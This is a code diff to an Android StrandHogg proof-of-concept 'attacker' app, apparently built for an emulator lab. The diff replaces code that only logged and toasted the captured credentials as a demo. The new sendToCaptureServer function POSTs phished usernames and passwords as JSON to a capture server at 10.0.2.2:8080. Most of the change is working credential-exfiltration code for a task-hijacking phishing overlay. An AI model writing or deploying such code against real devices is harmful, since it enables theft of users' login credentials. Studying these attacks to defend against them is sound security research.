@@ -4,6 +4,10 @@ import android.content.Intent
 import android.os.Bundle
 import android.util.Log
 import android.widget.Toast
+import java.io.OutputStreamWriter
+import java.net.HttpURLConnection
+import java.net.URL
+import org.json.JSONObject
 import androidx.activity.ComponentActivity
 import androidx.activity.compose.setContent
 import androidx.activity.enableEdgeToEdge
@@ -31,6 +35,7 @@ import androidx.compose.ui.unit.sp
 import com.example.strandhogg_1_attacker.ui.theme.Strandhogg_1_attackerTheme
 
 private const val VICTIM_PACKAGE = "com.example.strandhogg_1_legitimate"
+private const val CAPTURE_SERVER_URL = "http://10.0.2.2:8080/capture"
 
 class HijackActivity : ComponentActivity() {
     override fun onCreate(savedInstanceState: Bundle?) {
@@ -48,19 +53,40 @@ class HijackActivity : ComponentActivity() {
 
     override fun onNewIntent(intent: Intent) {
         super.onNewIntent(intent)
-        // Re-armed: park again instead of flashing the old fake login.
         moveTaskToBack(true)
     }
 
     private fun onCredentialsCaptured(username: String, password: String) {
-        Log.w("StrandHoggDemo", "Captured credentials: $username / $password")
-        Toast.makeText(this, "Captured (demo only): $username / $password", Toast.LENGTH_LONG).show()
-
+        sendToCaptureServer(username, password)
         packageManager.getLaunchIntentForPackage(VICTIM_PACKAGE)?.let {
             it.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
             startActivity(it)
         }
         finish()
+    }
+
+    private fun sendToCaptureServer(username: String, password: String) {
+        Thread {
+            try {
+                val url = URL(CAPTURE_SERVER_URL)
+                val connection = (url.openConnection() as HttpURLConnection).apply {
+                    requestMethod = "POST"
+                    setRequestProperty("Content-Type", "application/json; charset=utf-8")
+                    doOutput = true
+                    connectTimeout = 2000
+                    readTimeout = 2000
+                }
+                val body = JSONObject().apply {
+                    put("username", username)
+                    put("password", password)
+                }.toString()
+                OutputStreamWriter(connection.outputStream, Charsets.UTF_8).use { it.write(body) }
+                val responseCode = connection.responseCode
+                connection.disconnect()
+            } catch (e: Exception) {
+                Log.w("StrandHoggDemo", "Failed to reach capture server: ${e.message}")
+            }
+        }.start()
     }
 }
 
